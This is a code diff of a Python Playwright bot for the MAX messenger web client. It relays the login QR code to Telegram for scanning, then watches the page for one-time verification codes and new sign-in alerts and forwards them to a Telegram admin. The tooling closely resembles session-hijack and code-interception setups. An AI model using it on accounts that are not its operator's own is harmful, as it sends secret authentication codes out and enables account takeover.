@@ -1,8 +1,8 @@
 import asyncio
 import re
 from playwright.async_api import async_playwright
-from src.config import SESSION_DIR, HEADLESS
-from src.telegram import notify_admin
+from src.config import SESSION_DIR
+from src.telegram import notify_admin, send_photo
 
 MAX_URL = 'https://web.max.ru'
 
@@ -28,16 +28,17 @@ DOM_OBSERVER = """
 async def run_setup():
     '''opens visible browser for log into MAX'''
     print('=== SESSION SETTING MODE ===')
-    print('1. Log into MAX account in the open window.')
-    print('2. Wait for full loading of chats.')
-    print('3. Just close the browser windows - session will be saved in the "max_session" folder.')
 
     async with async_playwright() as p:
-        context = await p.chromium.launch_persistent_context(user_data_dir=str(SESSION_DIR), headless=False, viewport={'width': 1280, 'height': 800})
+        context = await p.chromium.launch_persistent_context(user_data_dir=str(SESSION_DIR), headless=True, viewport={'width': 1280, 'height': 800})
         page = context.pages[0] if context.pages else await context.new_page()
         await page.goto(MAX_URL)
 
-        await page.wait_for_event('close', timeout=0)
+        await asyncio.sleep(5)
+        screenshot = await page.screenshot()
+        await send_photo(screenshot, caption='<b>Scan the QR code to connect the bot:</b>')
+
+        await page.wait_for_selector('input, textarea, [contenteditable="true"]', timeout=120000)
         await context.close()
         print('[SUCCESS] Session saved!')
 
@@ -48,18 +49,18 @@ async def start_watcher():
         return
 
     async with async_playwright() as p:
-        context = await p.chromium.launch_persistent_context(user_data_dir=str(SESSION_DIR), headless=HEADLESS, viewport={'width': 1280, 'height': 800})
+        context = await p.chromium.launch_persistent_context(user_data_dir=str(SESSION_DIR), headless=True, viewport={'width': 1280, 'height': 800})
         page = context.pages[0] if context.pages else await context.new_page()
 
         async def handle_dom(text: str):
             print(f'[DOM] {repr(text[:200])}')
             low = text.lower()
             if len(low) > 500: return
-            formatted = re.sub(r'\b\d{4,8}\b', r'<code>\g<0></code>', text)
+            formatted = re.sub(r'\b\d{6}\b', r'<code>\g<0></code>', text)
             if ('код' in low and 'никому' in low) or ('code' in low and 'no one' in low):
                 print('[SUCCESS] Code detected in DOM! Sending to Telegram...')
                 await notify_admin(f'<b>Code from MAX:</b>\n{formatted[:3500]}')
-            elif ('новый вход' in low and 'это были не вы' in low) or ('new sign-in' in low and "it wasn't you" in low):
+            elif ('новый вход' in low and 'это были не вы' in low) or ('new sign-in' in low and "that wasn't you" in low):
                 print('[SUCCESS] Security message detected in DOM! Sending to Telegram...')
                 await notify_admin(f'<b>Security message from MAX:</b>\n{formatted[:3500]}')
 
